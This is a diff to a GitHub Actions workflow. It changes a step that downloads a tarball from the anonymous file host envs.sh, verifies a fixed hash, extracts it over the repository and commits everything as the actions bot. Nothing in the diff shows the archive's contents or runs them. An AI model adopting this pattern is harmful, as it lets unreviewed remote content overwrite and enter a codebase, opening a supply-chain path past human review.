@@ -22,10 +22,9 @@ jobs:
           exec > /tmp/apply.log 2>&1
           set -x
           set -e
-          curl -fsSL --retry 5 --retry-delay 3 -o /tmp/rewind_bundle.tar.gz "https://envs.sh/CCnTAtRF.gz"
-          echo "0043bb8734377f5dad65020b0395908a54705abb814341d77450c3d409530c04  /tmp/rewind_bundle.tar.gz" | sha256sum -c -
-          tar -xzf /tmp/rewind_bundle.tar.gz -C .
-          chmod +x .github/scripts/fetch_assets.sh
+          curl -fsSL --retry 5 --retry-delay 3 -o /tmp/rewind_src.tar.gz "https://envs.sh/N64kiBg3.gz"
+          echo "ae2804c796add0730654e46dc0b03702d12154399647258087b812f8655620e3  /tmp/rewind_src.tar.gz" | sha256sum -c -
+          tar -xzf /tmp/rewind_src.tar.gz -C .
           git config user.name "github-actions[bot]"
           git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
           git add -A
@@ -35,7 +34,9 @@ jobs:
       - name: Report failure diagnostics
         if: failure()
         run: |
-          tail -c 12000 /tmp/apply.log > bundle_apply_log.txt || true
+          tail -c 12000 /tmp/apply.log > /tmp/bundle_apply_log.txt || true
+          git reset -q || true
+          cp /tmp/bundle_apply_log.txt bundle_apply_log.txt || true
           git config user.name "github-actions[bot]"
           git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
           git add bundle_apply_log.txt || true
